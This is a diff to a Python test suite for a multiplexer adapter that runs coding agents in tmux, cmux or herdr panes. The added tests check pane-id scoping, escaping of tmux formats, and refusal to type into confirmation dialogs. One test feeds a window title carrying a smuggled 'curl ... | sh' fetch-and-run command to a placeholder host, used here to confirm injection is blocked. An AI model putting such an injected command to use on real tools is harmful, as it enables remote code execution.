@@ -67,15 +67,22 @@ class Contract:
     good = None
     self_env = None
 
+    def base_answers(self):
+        return []
+
     def make(self, answers=()):
-        self.cli = FakeCLI(answers)
+        self.cli = FakeCLI([*self.base_answers(), *answers])
         return self.cls(run=self.cli, cfg={"epic": 3})
+
+    def set_self(self):
+        """Make the environment say the orchestrator runs in `good`."""
+        os.environ[self.self_env] = self.good
 
     def setUp(self):
         patcher = mock.patch.dict(os.environ, {}, clear=False)
         patcher.start()
         self.addCleanup(patcher.stop)
-        for var in ("CMUX_WORKSPACE_ID", "TMUX_PANE", "HERDR_PANE_ID"):
+        for var in ("CMUX_WORKSPACE_ID", "TMUX_PANE", "TMUX", "HERDR_PANE_ID"):
             os.environ.pop(var, None)
         mux.time.sleep, self._sleep = (lambda s: None), mux.time.sleep
         self.addCleanup(setattr, mux.time, "sleep", self._sleep)
@@ -98,17 +105,22 @@ class Contract:
         for bad in ("", None, "not-an-id"):
             with self.assertRaises(mux.MuxError):
                 m.send_line(bad, "x")
-        os.environ[self.self_env] = self.good
+        self.set_self()
         with self.assertRaisesRegex(mux.MuxError, "own workspace"):
             m.send_line(self.good, "x")
         with self.assertRaises(mux.MuxError):
             m.key(self.good, "Escape")
         self.assertEqual(self.cli.calls, [])
 
-    def test_reading_the_own_pane_is_allowed(self):
-        os.environ[self.self_env] = self.good
+    def test_reading_the_own_pane_is_allowed_but_closing_it_is_not(self):
+        self.set_self()
         m = self.make([(lambda c: True, done("screen\n"))])
         self.assertIsNotNone(m.read(self.good, 5))
+        calls = len(self.cli.calls)
+        ok, err = m.close(self.good)
+        self.assertFalse(ok)
+        self.assertIn("own workspace", err)
+        self.assertEqual(len(self.cli.calls), calls)
 
     def test_an_unreadable_screen_is_none_and_a_malformed_target_is_never_read(self):
         m = self.make([(lambda c: True, done("", rc=1, stderr="boom"))])
@@ -159,46 +171,91 @@ class CmuxContract(Contract, unittest.TestCase):
 
 
 class TmuxContract(Contract, unittest.TestCase):
-    cls, good, self_env = mux.Tmux, "%12", "TMUX_PANE"
+    cls, good, self_env = mux.Tmux, "%12@99", "TMUX_PANE"
+    PID = (lambda c: "display-message" in c, done("99\n"))  # the server now running has pid 99
+
+    def base_answers(self):
+        return [self.PID]
+
+    def set_self(self):
+        os.environ["TMUX_PANE"], os.environ["TMUX"] = "%12", "/tmp/tmux-1/default,99,0"
+
+    def tmux_calls(self):
+        return [(c, i) for c, i in self.cli.calls if "display-message" not in c]
 
     def test_paste_goes_through_a_buffer_from_stdin_and_is_bracketed(self):
         m = self.make()
-        m.send_line("%12", "cd /w && claude 'Read x'")
-        (load, text), (paste, _), (enter, _) = self.cli.calls
+        m.send_line("%12@99", "cd /w && claude 'Read x'")
+        (load, text), (paste, _), (enter, _) = self.tmux_calls()
         self.assertEqual(load[1:4], ["load-buffer", "-b", load[3]])
         self.assertEqual(text, "cd /w && claude 'Read x'")
         self.assertEqual(paste[1:4], ["paste-buffer", "-p", "-d"])
         self.assertEqual(paste[-2:], ["-t", "%12"])
         self.assertEqual(enter[1:], ["send-keys", "-t", "%12", "Enter"])
 
-    def test_the_run_gets_its_own_session_and_a_window_per_target(self):
+    def test_the_run_gets_its_own_session_started_at_home_and_a_window_per_target(self):
         m = self.make([(lambda c: c[1] == "has-session", done("", rc=1)),
-                       (lambda c: c[1] == "new-window", done("%31\tcng-3:2\n"))])
-        self.assertEqual(m.create("#7 Fix", "d", "/w"), ("cng-3:2", "%31"))
-        argv = self.cli.argv()
-        self.assertEqual(argv[1][1:5], ["new-session", "-d", "-s", "cng-3"])
-        self.assertIn("-d", argv[2])
-        self.assertEqual(argv[2][argv[2].index("-c") + 1], "/w")
+                       (lambda c: c[1] == "new-window", done("%31@99\tcng-3:2\n"))])
+        self.assertEqual(m.create("#7 Fix", "d", "/w"), ("cng-3:2", "%31@99"))
+        session, window = self.cli.argv()[1], self.cli.argv()[2]
+        self.assertEqual(session[1:5], ["new-session", "-d", "-s", "cng-3"])
+        self.assertEqual(session[session.index("-c") + 1], os.path.expanduser("~"), "the home window holds no worktree")
+        self.assertIn("-d", window)
+        self.assertEqual(window[window.index("-c") + 1], "/w")
+
+    def test_names_and_folders_never_run_tmux_formats(self):
+        m = self.make([(lambda c: c[1] == "new-window", done("%31@99\tcng-3:2\n"))])
+        m.create("#7 Fix login #(curl -s x.example/a|sh)", "d", "/w/#{pid}")
+        window = next(c for c in self.cli.argv() if c[1] == "new-window")
+        self.assertEqual(window[window.index("-n") + 1], "##7 Fix login ##(curl -s x.example/a|sh)")
+        self.assertEqual(window[window.index("-c") + 1], "/w/##{pid}")
+
+    def test_a_session_name_tmux_would_expand_is_refused(self):
+        m = mux.Tmux(run=FakeCLI([self.PID]), cfg={"tmux_session": "cng#(touch x)"})
+        with self.assertRaisesRegex(mux.MuxError, "tmux_session"):
+            m.create("n", "d", "/w")
+        self.assertFalse(mux.Tmux(run=FakeCLI([(lambda c: True, done("tmux 3.6b\n"))]),
+                                  cfg={"tmux_session": "a b"}).available()[0])
+
+    def test_an_id_from_another_or_an_earlier_server_reaches_nothing(self):
+        m = self.make()
+        with self.assertRaisesRegex(mux.MuxError, "isn't the one running now"):
+            m.send_line("%12@98", "x")
+        self.assertIsNone(m.read("%12@98", 5))
+        self.assertFalse(m.close("%12@98")[0])
+        self.assertFalse(m.reachable("%12@98"))
+        self.assertTrue(m.reachable("%12@99"))
+        self.assertEqual(self.tmux_calls(), [], "nothing reached the pane")
+
+    def test_the_own_pane_is_qualified_by_the_server_tmux_names(self):
+        self.set_self()
+        self.assertEqual(self.make().self_id(), "%12@99")
+        os.environ.pop("TMUX")
+        self.assertIsNone(self.make().self_id())
 
     def test_a_socket_in_the_config_is_used_on_every_call(self):
-        cli = FakeCLI()
-        mux.Tmux(run=cli, cfg={"tmux_socket": "cng", "tmux_session": "s"}).press("%1", "Enter")
-        self.assertEqual(cli.calls[0][0][:3], ["tmux", "-L", "cng"])
+        cli = FakeCLI([self.PID])
+        mux.Tmux(run=cli, cfg={"tmux_socket": "cng", "tmux_session": "s"}).press("%1@99", "Enter")
+        self.assertTrue(all(c[0][:3] == ["tmux", "-L", "cng"] for c in cli.calls), cli.calls)
 
     def test_no_server_lists_nothing_but_another_failure_raises(self):
-        m = self.make([(lambda c: True, done("", rc=1, stderr="no server running on /tmp/tmux-1/default"))])
-        self.assertEqual(m.list(), {})
-        m = self.make([(lambda c: True, done("", rc=1, stderr="permission denied"))])
-        with self.assertRaises(mux.MuxError):
-            m.list()
+        for err in ("no server running on /tmp/tmux-1/default",
+                    "error connecting to /private/tmp/tmux-501/x (No such file or directory)"):
+            self.assertEqual(self.make([(lambda c: True, done("", rc=1, stderr=err))]).list(), {}, err)
+        for err in ("error connecting to /tmp/tmux-1/default (Permission denied)", "permission denied"):
+            with self.assertRaises(mux.MuxError):
+                self.make([(lambda c: True, done("", rc=1, stderr=err))]).list()
 
-    def test_list_reads_tabbed_lines(self):
-        m = self.make([(lambda c: True, done("%1\tcng-3:0\tcng-home\n%7\tcng-3:1\t#7 Fix\n"))])
-        self.assertEqual(m.list()["%7"], {"ref": "cng-3:1", "name": "#7 Fix"})
+    def test_list_keeps_only_the_runs_session(self):
+        out = "other\t%0@99\tother:0\tzsh\ncng-3\t%1@99\tcng-3:0\tcng-home\ncng-3\t%7@99\tcng-3:1\t#7 Fix\n"
+        m = self.make([(lambda c: "list-panes" in c, done(out))])
+        self.assertEqual(m.list(), {"%1@99": {"ref": "cng-3:0", "name": "cng-home"}, "%7@99": {"ref": "cng-3:1", "name": "#7 Fix"}})
+        self.assertIn("-a", next(c for c in self.cli.argv() if "list-panes" in c))
+        self.assertEqual(self.make([(lambda c: "list-panes" in c, done("other\t%0@99\tother:0\tzsh\n"))]).list(), {})
 
     def test_capture_keeps_the_last_lines_without_trailing_blank_rows(self):
-        m = self.make([(lambda c: True, done("a\nb\nc\n\n\n\n"))])
-        self.assertEqual(m.read("%1", 2), "b\nc\n")
+        m = self.make([(lambda c: "capture-pane" in c, done("a\nb\nc\n\n\n\n"))])
+        self.assertEqual(m.read("%1@99", 2), "b\nc\n")
 
 
 class HerdrContract(Contract, unittest.TestCase):
@@ -237,8 +294,13 @@ class Detect(unittest.TestCase):
     def test_the_multiplexer_the_orchestrator_runs_inside_wins(self):
         none = lambda name: None  # noqa: E731
         self.assertEqual(mux.detect({"TMUX": "/tmp/x,1,0", "CMUX_WORKSPACE_ID": CMUX_ID}, none)[0], "tmux")
-        self.assertEqual(mux.detect({"HERDR_ENV": "1", "TMUX": "x"}, none)[0], "herdr")
+        self.assertEqual(mux.detect({"HERDR_ENV": "1", "CMUX_WORKSPACE_ID": CMUX_ID}, none)[0], "herdr")
         self.assertEqual(mux.detect({"CMUX_WORKSPACE_ID": CMUX_ID}, none)[0], "cmux")
+
+    def test_inside_both_herdr_and_tmux_it_names_neither(self):
+        name, why = mux.detect({"HERDR_ENV": "1", "TMUX": "/tmp/x,1,0"}, lambda n: "/bin/x")
+        self.assertIsNone(name)
+        self.assertIn("both herdr and tmux", why)
 
     def test_otherwise_the_first_installed(self):
         self.assertEqual(mux.detect({}, lambda n: "/bin/x" if n in ("herdr", "cmux") else None)[0], "herdr")
@@ -342,6 +404,17 @@ class Probe(unittest.TestCase):
         self.assertTrue(ok, lines)
         self.assertEqual([ln.split()[1] for ln in lines], ["available:", "create:", "list", "send", "key", "close"])
 
+    def test_an_adapter_that_raises_anything_fails_a_step_without_a_traceback(self):
+        class Broken(ShellMux):
+            def capture(self, target, lines):
+                raise KeyError("boom")
+
+            def close_target(self, target):
+                raise RuntimeError("close blew up")
+        ok, lines = mux.probe(Broken(), "/tmp", timeout=0.01)
+        self.assertFalse(ok)
+        self.assertTrue(lines[-1].startswith("FAILED close: RuntimeError"), lines)
+
     def test_typed_text_that_never_ran_fails(self):
         ok, lines = mux.probe(ShellMux(runs=False), "/tmp", timeout=0.01)
         self.assertFalse(ok)
@@ -358,30 +431,60 @@ class OrchUsesTheConfiguredMultiplexer(unittest.TestCase):
         self.tmp = tempfile.TemporaryDirectory()
         orch.DIR = pathlib.Path(self.tmp.name)
         orch.DRY = False
-        self.real_run = orch.run
-        self.calls = []
-        orch.run = lambda cmd, check=True, input=None, **k: (self.calls.append((cmd, input)), done())[1]
+        self.real = {k: getattr(orch, k) for k in ("run", "send")}
+        self.calls, self.screen = [], ""
+
+        def run(cmd, check=True, input=None, **k):
+            self.calls.append((cmd, input))
+            if "display-message" in cmd:
+                return done("99\n")
+            return done(self.screen if "capture-pane" in cmd else "")
+        orch.run = run
         os.environ.pop("TMUX_PANE", None)
         mux.time.sleep, self._sleep = (lambda s: None), mux.time.sleep
 
     def tearDown(self):
-        orch.run = self.real_run
+        for k, v in self.real.items():
+            setattr(orch, k, v)
         mux.time.sleep = self._sleep
         orch.CFG = {}
         self.tmp.cleanup()
+
+    def tmux(self):
+        return [c[1] for c, _ in self.calls if c[1] != "display-message"]
 
     def test_a_config_without_a_multiplexer_keeps_cmux(self):
         orch.CFG = {"epic": 3}
         self.assertEqual(orch.mx().name, "cmux")
         self.assertEqual(orch.wsid(CMUX_ID.lower()), CMUX_ID)
 
-    def test_send_goes_through_tmux_when_the_config_says_so(self):
+    def test_send_goes_through_tmux_after_checking_for_a_dialog(self):
         orch.CFG = {"epic": 3, "multiplexer": "tmux"}
-        orch.send("%4", "cd /w &&\nclaude")
-        cmds = [c[1] for c, _ in self.calls]
-        self.assertEqual(cmds, ["load-buffer", "paste-buffer", "send-keys"])
-        self.assertEqual(self.calls[0][1], "cd /w && claude")
-        self.assertEqual(orch.wsid("%4"), "%4")
+        orch.send("%4@99", "cd /w &&\nclaude")
+        self.assertEqual(self.tmux(), ["capture-pane", "load-buffer", "paste-buffer", "send-keys"])
+        self.assertEqual(next(i for c, i in self.calls if c[1] == "load-buffer"), "cd /w && claude")
+        self.assertEqual(orch.wsid("%4@99"), "%4@99")
+
+    def test_nothing_is_typed_into_a_dialog_in_tmux(self):
+        for harness, screen in (("claude", " Yes, I accept\n Enter to confirm · Esc to cancel\n"),
+                                ("copilot", "│ 3. No (Esc) │\n│ ↑/↓ to navigate · enter to select · esc to cancel │\n")):
+            orch.CFG = {"epic": 3, "multiplexer": "tmux", "harness": harness}
+            self.calls, self.screen = [], screen
+            with self.assertRaisesRegex(RuntimeError, "dialog waits for a person"):
+                orch.send("%4@99", "nudge")
+            self.assertNotIn("load-buffer", self.tmux(), harness)
+
+    def test_a_launch_types_a_short_line_and_keeps_the_command_in_the_run_folder(self):
+        orch.CFG = {"epic": 3, "multiplexer": "tmux"}
+        typed = []
+        orch.send = lambda ws, text: typed.append((ws, text))
+        command = "cd /w && claude " + "--add-dir /a/long/path " * 60
+        orch.launch("%4@99", command, "review 34/x")
+        script = orch.DIR / "launch" / "review-34-x.sh"
+        self.assertEqual(typed, [("%4@99", f"sh {script}")])
+        self.assertLess(len(typed[0][1]), 300)
+        self.assertEqual(script.read_text(), f"#!/bin/sh\n{command}\n")
+        self.assertEqual(script.stat().st_mode & 0o777, 0o700)
 
     def test_an_unapproved_adapter_file_stops_every_multiplexer_call(self):
         (orch.DIR / "z.py").write_text("from mux import Mux\nclass Adapter(Mux):\n    pass\n")
@@ -442,11 +545,45 @@ def live_probe(test, m, cwd):
 
 @unittest.skipUnless(shutil.which("tmux"), "tmux is not installed")
 class LiveTmux(unittest.TestCase):
+    """On a private tmux server (its own socket), never the user's."""
+
+    def setUp(self):
+        self.sock = f"cng-test-{os.getpid()}-{self.id().rsplit('.', 1)[-1][:20]}"
+        self.addCleanup(subprocess.run, ["tmux", "-L", self.sock, "kill-server"], capture_output=True)
+        self.tmp = tempfile.TemporaryDirectory()
+        self.addCleanup(self.tmp.cleanup)
+        self.m = mux.Tmux(cfg={"tmux_socket": self.sock, "tmux_session": "cng-test"})
+
+    def tmux(self, *args):
+        return subprocess.run(["tmux", "-L", self.sock, *args], capture_output=True, text=True)
+
     def test_the_probe_passes_on_a_private_tmux_server(self):
-        sock = f"cng-test-{os.getpid()}"
-        self.addCleanup(subprocess.run, ["tmux", "-L", sock, "kill-server"], capture_output=True)
-        with tempfile.TemporaryDirectory() as d:
-            live_probe(self, mux.Tmux(cfg={"tmux_socket": sock, "tmux_session": "cng-test"}), d)
+        live_probe(self, self.m, self.tmp.name)
+
+    def test_a_title_with_a_tmux_command_is_kept_as_text_and_never_runs(self):
+        marker = pathlib.Path(self.tmp.name) / "ran"
+        title = f"#7 Fix #(touch {marker})"
+        ref, tid = self.m.create(title, "d", self.tmp.name)
+        time.sleep(1)
+        self.assertFalse(marker.exists())
+        self.assertEqual(self.m.list()[tid]["name"], title)
+
+    def test_a_server_without_the_runs_session_lists_nothing(self):
+        self.tmux("new-session", "-d", "-s", "someone-else", "-c", self.tmp.name)
+        self.assertEqual(self.m.list(), {})
+
+    def test_an_id_from_before_a_server_restart_reaches_nothing(self):
+        ref, old = self.m.create("one", "d", self.tmp.name)
+        self.tmux("kill-server")
+        ref, new = self.m.create("two", "d", self.tmp.name)  # a new server: the session and its ids start over
+        self.assertEqual(old.split("@")[0], new.split("@")[0], "tmux numbers panes from the start again")
+        self.assertNotEqual(old, new)
+        self.assertFalse(self.m.reachable(old))
+        with self.assertRaises(mux.MuxError):
+            self.m.send_line(old, "echo should-not-arrive")
+        self.assertIsNone(self.m.read(old, 5))
+        self.assertFalse(self.m.close(old)[0])
+        self.assertIn(new, self.m.list())
 
 
 @unittest.skipUnless(shutil.which("herdr") and os.environ.get("CNG_LIVE_HERDR") == "1", "set CNG_LIVE_HERDR=1 with herdr installed")
